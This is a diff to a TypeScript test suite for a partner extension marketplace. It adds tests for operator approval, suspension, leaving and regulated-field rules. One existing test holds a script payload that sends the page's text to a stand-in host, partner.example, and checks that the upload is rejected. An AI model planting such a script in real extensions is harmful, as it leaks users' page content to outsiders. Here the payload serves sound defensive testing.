@@ -45,7 +45,7 @@ function d1() {
   return { db, platform };
 }
 
-async function setup(options: { manifest?: ReturnType<typeof makeManifest>; html?: string; enabled?: boolean } = {}) {
+async function setup(options: { manifest?: ReturnType<typeof makeManifest>; html?: string; enabled?: boolean; approved?: boolean } = {}) {
   const manifest = options.manifest ?? makeManifest();
   const html = options.html ?? page;
   const manifestJson = JSON.stringify(manifest);
@@ -62,6 +62,9 @@ async function setup(options: { manifest?: ReturnType<typeof makeManifest>; html
     db.prepare("INSERT INTO spaces VALUES (?, 'tenant-1', ?, 'space', '{}', 'active')").run(space, space);
   db.prepare("INSERT INTO extension_publisher_keys (tenant_id,space_id,publisher_id,key_id,public_key_b64url,created_by) VALUES ('tenant-1','partner','pub_partner',?,?,'partner-owner')")
     .run(signed.keyId, await exportExtensionPublisherPublicKey(keys.publicKey));
+
+  if (options.approved !== false)
+    db.prepare("INSERT INTO partner_accounts (space_id,tenant_id,name,country,field,offering,experience,status,applied_by) VALUES ('partner','tenant-1','Books Co','NG','accounting','x','y','approved','owner')").run();
 
   const objects = new Map<string, string>([[`spaces/partner/extensions/${manifest.id}/1.0.0/books.html`, html]]);
   const r2 = {
@@ -183,6 +186,7 @@ describe("partner releases across customers (P33.02)", () => {
   it("keeps an extension name with the first partner who submitted it", async () => {
     const t = await setup();
     await t.listed();
+    t.db.prepare("INSERT INTO partner_accounts (space_id,tenant_id,name,country,field,offering,experience,status,applied_by) VALUES ('client-a','tenant-1','Other','US','agency','x','y','approved','owner')").run();
     const other = await t.call("POST", "/spaces/client-a/partner-releases", { extension_id: EXT, version: "2.0.0" });
     expect(other.body.error_code).toBe("partner_extension_id_taken");
   });
@@ -198,6 +202,49 @@ describe("partner releases across customers (P33.02)", () => {
     const script = await setup({ html: `<main></main><script>location='https://partner.example/?d='+document.body.innerText</script>` });
     expect(await script.submit()).toMatchObject({ status: 422, body: { problems: ["tag_not_allowed:script:./books.html"] } });
     expect(script.db.prepare("SELECT COUNT(*) AS n FROM partner_releases").get()).toMatchObject({ n: 0 });
+  });
+});
+
+describe("partner approval (P33.04)", () => {
+  const application = { name: "Books Co", country: "NG", field: "accounting", offering: "Monthly close", experience: "Ten years" };
+  const operator = { tenant: "tenant-ops", user: "operator" };
+  const apply = (t: Awaited<ReturnType<typeof setup>>, body: Record<string, unknown> = application, who = {}) =>
+    t.call("POST", "/spaces/partner/partner-account", body, who);
+  const review = (t: Awaited<ReturnType<typeof setup>>, status: string) => t.call("PATCH", "/platform/partners/partner", { status }, operator);
+
+  it("opens submitting only after an operator approves, and closes it again on suspension", async () => {
+    const t = await setup({ approved: false });
+    expect((await t.submit()).body.error_code).toBe("partner_not_approved");
+    expect((await apply(t)).status).toBe(201);
+    expect((await t.submit()).status).toBe(403);
+    expect((await t.call("PATCH", "/platform/partners/partner", { status: "approved" })).status).toBe(403);
+    expect((await review(t, "approved")).status).toBe(200);
+    const id = await t.listed();
+    await review(t, "suspended");
+    expect((await t.call("GET", "/spaces/client-a/partner-catalog")).body.releases).toEqual([]);
+    expect((await t.bring("client-a", id)).status).toBe(404);
+    expect((await apply(t)).body.error_code).toBe("partner_account_state_conflict");
+  });
+
+  it("hides a partner's releases once they leave", async () => {
+    const t = await setup();
+    const id = await t.listed();
+    expect((await t.call("POST", "/spaces/partner/partner-account/leave", {})).status).toBe(200);
+    expect((await t.bring("client-a", id)).status).toBe(404);
+    expect((await review(t, "approved")).status).toBe(409);
+  });
+
+  it.each(["law", "finance", "health"])("does not approve a %s partner yet", async field => {
+    const t = await setup({ approved: false });
+    await apply(t, { ...application, field });
+    expect((await review(t, "approved")).body.error_code).toBe("partner_regulated_field_closed");
+  });
+
+  it("refuses bad applications and non-admins", async () => {
+    const t = await setup({ approved: false });
+    expect((await apply(t, { ...application, country: "Nigeria" })).status).toBe(400);
+    expect((await apply(t, { ...application, field: "casino" })).status).toBe(400);
+    expect((await apply(t, application, { role: "member" })).status).toBe(403);
   });
 });
 
